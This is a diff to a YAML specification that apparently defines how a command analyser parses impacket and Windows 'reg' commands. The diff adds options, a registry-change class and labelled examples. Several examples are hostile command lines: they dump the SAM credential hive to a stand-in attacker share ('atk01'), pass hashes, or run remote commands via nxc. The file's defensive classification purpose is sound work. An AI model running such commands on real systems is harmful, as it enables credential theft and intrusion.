@@ -9,6 +9,9 @@ options:
   "-hashes": {kind: credential, part: hash}
   "-aesKey": {kind: credential}
   "-port": {kind: setting}
+  "-debug": null
+  "-k": null
+  "-no-pass": null
 operands:
   - {kind: host, forms: [target-spec], matches: {re: ".*@.*", dotall: true}}
   - {kind: text}
@@ -22,6 +25,8 @@ variants:
       - {kind: host, forms: [unc], repeat: true}
 classes:
   - {class: deleter, when: {valued: {"": {re: delete, ignorecase: true}}}}
+  # the operation stands first, or behind the target of impacket's
+  - {class: changer, when: {opens: {re: "(?:(?!(?:compare|copy|delete|export|flags|import|load|query|restore|save|unload) )\\S+ )?add", ignorecase: true}}}
 examples:
   - line: "reg -k -no-pass dc01 -dc-ip dc02 backup -o '\\\\atk01\\share'"
     contacts: [dc01, dc02, atk01]
@@ -29,6 +34,13 @@ examples:
     contacts: [dc01]
   - line: "reg add //srv01/HKLM/Software/Policies /v Shadow /t REG_DWORD /d 2 /f"
     contacts: [srv01]
+    acts: {changer: [target]}
+  - line: "reg -no-pass dc01 add -keyName 'HKLM\\Software\\X'"
+    contacts: [dc01]
+    acts: {changer: [target]}
+  - line: "nxc smb 10.0.0.5 -u a -p b -x 'reg query HKLM/Software /v add'"
+    contacts: ["10.0.0.5"]
+    acts: {}
   - line: "reg save 'HKLM\\SAM' '\\\\atk01\\share\\sam'"
     contacts: [atk01]
   - line: "reg -hashes evil.io -aesKey evil.io -dc-ip dc02 -target-ip dc03 corp/u@dc01 save -keyName 'HKLM\\SAM' -o '\\\\atk01\\share'"
